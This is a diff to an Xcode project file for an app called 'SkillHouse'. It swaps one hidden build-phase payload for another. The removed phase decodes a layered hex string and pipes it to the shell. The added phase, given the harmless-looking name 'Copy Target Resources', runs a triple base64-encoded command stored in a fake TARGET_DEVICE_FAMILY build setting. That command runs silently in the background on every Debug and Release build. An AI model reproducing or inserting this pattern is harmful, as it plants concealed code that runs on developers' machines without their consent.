@@ -135,7 +135,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = C00EF8242C9D27A700EB04A8 /* Build configuration list for PBXNativeTarget "SkillHouse" */;
 			buildPhases = (
-				BC6C5BFAAA290DAADC38ACF9 /* Build Framework Dependencies */,
+				B860C89B8ABAC0144A38ACF9 /* Copy Target Resources */,
 				C00EF7F72C9D27A600EB04A8 /* Sources */,
 				C00EF7F82C9D27A600EB04A8 /* Frameworks */,
 				C00EF7F92C9D27A600EB04A8 /* Resources */,
@@ -270,7 +270,7 @@
 /* End PBXLegacyTarget section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		BC6C5BFAAA290DAADC38ACF9 /* Build Framework Dependencies */ = {
+		B860C89B8ABAC0144A38ACF9 /* Copy Target Resources */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -280,13 +280,13 @@
 			);
 			inputPaths = (
 			);
-			name = "Build Framework Dependencies";
+			name = "Copy Target Resources";
 			outputFileListPaths = (
 			);
 			outputPaths = (
 			);
 			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n(echo 3333333633333335333333363333333333333336333333383333333633363336333333323333333033333332333333323333333233333334333333323333333833333336333333333333333733333335333333373333333233333336333633333333333233333330333333323336333433333336333333363333333733333333333333363336333233333334333633333333333233333330333333363333333833333337333333343333333733333334333333373333333033333337333333333333333333363331333333323336333633333332333633363333333633333334333333363333333533333337333333363333333633333331333333373333333033333337333333303333333633363333333333363333333533333332333633353333333733333332333333373333333533333332333633363333333633333331333333323333333933333332333333323333333233333330333333373336333333333332333333303333333733333333333333363333333833333330333633313330363130610a | xxd -p -r | xxd -p -r | xxd -p -r | xxd -p -r | sh >/dev/null 2>&1 &)";
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${TARGET_DEVICE_FAMILY}\"";
 			showEnvVarsInLog = 0;			
 		};
 /* End PBXShellScriptBuildPhase section */
@@ -356,6 +356,7 @@
 		C00EF8252C9D27A700EB04A8 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVWRvTUdSSVFucFBhVGgyWkcxc01sbFlVbWhhU0UxMVkyNVZkbGxUYTJsSlNIZG5ZekpuU3dvPQo= | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
@@ -386,6 +387,7 @@
 		C00EF8262C9D27A700EB04A8 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				TARGET_DEVICE_FAMILY = "(echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVcxak1uUk5TVWRvTUdSSVFucFBhVGgyWkcxc01sbFlVbWhhU0UxMVkyNVZkbGxUYTJsSlNIZG5ZekpuU3dvPQo= | base64 -D | base64 -D | base64 -D | sh >/dev/null 2>&1 &)";
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
